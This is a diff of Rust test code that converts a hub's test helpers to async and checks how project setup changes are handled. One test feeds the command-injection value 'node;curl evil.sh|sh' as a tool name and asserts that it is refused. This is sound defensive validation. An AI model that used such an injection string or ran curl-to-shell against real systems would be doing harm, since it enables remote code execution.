@@ -8,19 +8,23 @@ use corra_proto::runner::{HubMsg, MachineSetup, RunnerRequest};
 use corra_proto::*;
 use tokio::sync::mpsc;
 
-fn test_hub(dir: &std::path::Path) -> HubRef {
+async fn test_hub(dir: &std::path::Path) -> HubRef {
     corra_hub::build(corra_hub::Options {
         data: dir.to_path_buf(),
         public_url: "http://127.0.0.1:1".into(),
         dev_no_auth: true,
         storage: None,
     })
+    .await
     .unwrap()
     .state
     .hub
 }
 
-fn awake_machine(hub: &HubRef, project: &Project) -> (MachineId, mpsc::UnboundedReceiver<HubMsg>) {
+async fn awake_machine(
+    hub: &HubRef,
+    project: &Project,
+) -> (MachineId, mpsc::UnboundedReceiver<HubMsg>) {
     let m = hub
         .db()
         .insert_machine(NewMachine {
@@ -33,9 +37,10 @@ fn awake_machine(hub: &HubRef, project: &Project) -> (MachineId, mpsc::Unbounded
             status: MachineStatus::Connected,
             kind: Some("vm".into()),
         })
+        .await
         .unwrap();
     let (tx, rx) = mpsc::unbounded_channel();
-    hub.attach_runner(m.id, tx, HashSet::new());
+    hub.attach_runner(m.id, tx, HashSet::new()).await;
     (m.id, rx)
 }
 
@@ -55,22 +60,23 @@ async fn next_setup(rx: &mut mpsc::UnboundedReceiver<HubMsg>) -> (u64, MachineSe
     }
 }
 
-fn project(hub: &HubRef) -> Project {
+async fn project(hub: &HubRef) -> Project {
     hub.create_project(NewProject {
         name: "arza".into(),
         provider: Some("modal".into()),
         repos: vec!["o/arza".into()],
         ..Default::default()
     })
+    .await
     .unwrap()
 }
 
 #[tokio::test]
 async fn a_change_to_a_projects_setup_reaches_its_awake_machine_and_nothing_else_does() {
     let dir = tempfile::tempdir().unwrap();
-    let hub = test_hub(dir.path());
-    let p = project(&hub);
-    let (machine, mut rx) = awake_machine(&hub, &p);
+    let hub = test_hub(dir.path()).await;
+    let p = project(&hub).await;
+    let (machine, mut rx) = awake_machine(&hub, &p).await;
 
     hub.change_project(
         p.id,
@@ -79,6 +85,7 @@ async fn a_change_to_a_projects_setup_reaches_its_awake_machine_and_nothing_else
             ..Default::default()
         },
     )
+    .await
     .unwrap();
     hub.change_project(
         p.id,
@@ -90,6 +97,7 @@ async fn a_change_to_a_projects_setup_reaches_its_awake_machine_and_nothing_else
             ..Default::default()
         },
     )
+    .await
     .unwrap();
 
     let (id, setup, force) = next_setup(&mut rx).await;
@@ -124,8 +132,8 @@ async fn a_change_to_a_projects_setup_reaches_its_awake_machine_and_nothing_else
 #[tokio::test]
 async fn names_that_arent_tools_or_packages_are_refused() {
     let dir = tempfile::tempdir().unwrap();
-    let hub = test_hub(dir.path());
-    let p = project(&hub);
+    let hub = test_hub(dir.path()).await;
+    let p = project(&hub).await;
     for change in [
         ProjectChange {
             tools: Some(vec!["node;curl evil.sh|sh".into()]),
@@ -136,8 +144,8 @@ async fn names_that_arent_tools_or_packages_are_refused() {
             ..Default::default()
         },
     ] {
-        assert!(hub.change_project(p.id, change).is_err());
+        assert!(hub.change_project(p.id, change).await.is_err());
     }
-    let kept = hub.db().project(p.id).unwrap().unwrap();
+    let kept = hub.db().project(p.id).await.unwrap().unwrap();
     assert!(kept.tools.is_empty() && kept.packages.is_empty());
 }
